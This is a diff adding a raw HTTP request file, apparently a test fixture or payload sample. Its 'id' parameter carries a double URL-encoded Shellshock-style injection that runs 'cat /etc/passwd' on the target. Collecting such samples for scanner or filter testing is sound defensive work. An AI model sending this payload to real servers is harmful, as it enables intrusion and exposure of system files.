@@ -1,0 +1,4 @@
+GET /a?id=%2528%2529%2B%257B%2B%253A%253B%257D%253B%2Bcat%2B%252Fetc%252Fpasswd HTTP/1.1
+Host: demo.example.com
+Connection: close
+
